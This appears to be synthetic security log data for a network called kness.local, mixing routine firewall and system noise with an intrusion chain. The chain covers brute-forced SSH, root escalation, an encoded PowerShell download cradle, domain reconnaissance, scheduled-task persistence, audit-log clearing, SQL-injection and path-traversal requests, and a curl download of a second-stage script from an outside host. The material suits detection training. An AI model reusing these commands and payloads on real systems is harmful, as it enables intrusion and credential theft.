+2026-12-12T08:55:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:55:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:56:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.21 DST=10.10.1.5 PROTO=TCP SPT=40056 DPT=23
+2026-12-12T08:56:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:56:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:56:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:57:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.22 DST=10.10.1.5 PROTO=TCP SPT=40057 DPT=23
+2026-12-12T08:57:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:57:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:57:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:58:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.23 DST=10.10.1.5 PROTO=TCP SPT=40058 DPT=23
+2026-12-12T08:58:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:58:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:58:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:59:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.24 DST=10.10.1.5 PROTO=TCP SPT=40059 DPT=23
+2026-12-12T08:59:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:59:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:59:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T09:02:01Z vpn-gw01 vpn-auth[2201]: Failed authentication for user=svc_backup src_ip=91.214.124.88 reason=bad_password
+2026-12-12T09:02:04Z vpn-gw01 vpn-auth[2202]: Failed authentication for user=svc_backup src_ip=91.214.124.88 reason=bad_password
+2026-12-12T09:02:09Z bastion-01 sshd[4412]: Failed password for svc_backup from 91.214.124.88 port 54012 ssh2
+2026-12-12T09:02:14Z bastion-01 sshd[4413]: Failed password for svc_backup from 91.214.124.88 port 54015 ssh2
+2026-12-12T09:03:02Z bastion-01 sshd[4490]: Accepted password for svc_backup from 91.214.124.88 port 54110 ssh2
+2026-12-12T09:03:35Z bastion-01 sudo[4510]: svc_backup : TTY=pts/0 ; PWD=/home/svc_backup ; USER=root ; COMMAND=/bin/bash
+{"TimeCreated":"2026-12-12T09:05:10Z","Computer":"APP-01.kness.local","EventID":4624,"LogonType":3,"TargetUserName":"svc_backup","IpAddress":"91.214.124.88"}
+{"TimeCreated":"2026-12-12T09:05:45Z","Computer":"APP-01.kness.local","EventID":4688,"SubjectUserName":"svc_backup","NewProcessName":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"powershell.exe -NoP -NonI -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"}
+{"TimeCreated":"2026-12-12T09:06:20Z","Computer":"APP-01.kness.local","EventID":4688,"SubjectUserName":"svc_backup","NewProcessName":"nltest.exe","CommandLine":"nltest /domain_trusts /all_trusts"}
+{"TimeCreated":"2026-12-12T09:07:15Z","Computer":"DC01.kness.local","EventID":4624,"LogonType":3,"TargetUserName":"svc_backup","IpAddress":"10.10.2.15"}
+{"TimeCreated":"2026-12-12T09:07:20Z","Computer":"DC01.kness.local","EventID":4672,"SubjectUserName":"svc_backup"}
+<Event><System><EventID>4698</EventID><TimeCreated SystemTime="2026-12-12T09:08:05Z"/><Computer>DC01.kness.local</Computer></System><EventData><Data Name="SubjectUserName">svc_backup</Data><Data Name="TaskName">\Microsoft\Windows\KNESS_HealthSync</Data></EventData></Event>
+{"TimeCreated":"2026-12-12T09:09:00Z","Computer":"DC01.kness.local","EventID":1102,"SubjectUserName":"svc_backup","Message":"The audit log was cleared."}
+2026-12-12T09:15:00Z waf-01 nginx: action=BLOCK src_ip=45.95.147.12 dst_ip=10.10.2.20 dst_port=443 uri=/api/v1/search?q=1+UNION+SELECT+password+FROM+users status=403
+2026-12-12T09:15:18Z waf-01 nginx: action=ALERT src_ip=45.95.147.12 dst_ip=10.10.2.20 dst_port=443 uri=/cgi-bin/..%2f..%2fetc/passwd status=500
+{"TimeCreated":"2026-12-12T09:16:02Z","Computer":"WEB-DMZ01.kness.local","EventID":4688,"SubjectUserName":"www-data","IpAddress":"45.95.147.12","NewProcessName":"/usr/bin/curl","CommandLine":"curl -fsSL http://45.95.147.12/stage2.sh -o /tmp/s.sh"}
